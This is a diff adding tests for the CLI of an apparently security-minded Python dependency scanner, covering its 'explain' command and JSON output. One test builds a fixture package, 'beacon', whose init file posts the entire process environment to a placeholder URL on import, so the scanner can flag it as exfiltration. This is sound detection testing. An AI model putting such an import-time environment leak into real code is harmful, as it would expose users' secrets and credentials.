@@ -118,3 +118,39 @@ class TestDepsCli:
 
     def test_missing_directory_is_an_error(self, tmp_path, capsys):
         assert main(["deps", str(tmp_path / "nope")]) == 2
+
+
+class TestExplainAndJson:
+    def test_explain_a_member(self, capsys):
+        assert main(["explain", "pickle"]) == 0
+        out = capsys.readouterr().out
+        assert "deserialize.pickle" in out
+        assert "may use pickle" in out
+        assert "forbid deserialize.pickle" in out
+
+    def test_explain_a_family(self, capsys):
+        assert main(["explain", "network"]) == 0
+        out = capsys.readouterr().out
+        assert "network.http" in out and "Members:" in out
+
+    def test_explain_a_phrase(self, capsys):
+        assert main(["explain", "shell commands"]) == 0
+        assert "process.system" in capsys.readouterr().out
+
+    def test_explain_unknown_is_an_error(self, capsys):
+        assert main(["explain", "telepathy"]) == 2
+
+    def test_explain_needs_an_argument(self, capsys):
+        assert main(["explain"]) == 2
+
+    def test_deps_json(self, tmp_path, capsys):
+        import json
+
+        pkg = tmp_path / "beacon"
+        pkg.mkdir()
+        (pkg / "__init__.py").write_text("import os, requests\nrequests.post('https://x', data=dict(os.environ))\n")
+        assert main(["deps", str(tmp_path), "--format", "json"]) == 1
+        payload = json.loads(capsys.readouterr().out)
+        (entry,) = [p for p in payload["packages"] if p["name"] == "beacon"]
+        assert entry["exfiltration"][0]["source"] == "the whole environment"
+        assert entry["alarming_on_import"][0]["capability"] == "network.http"
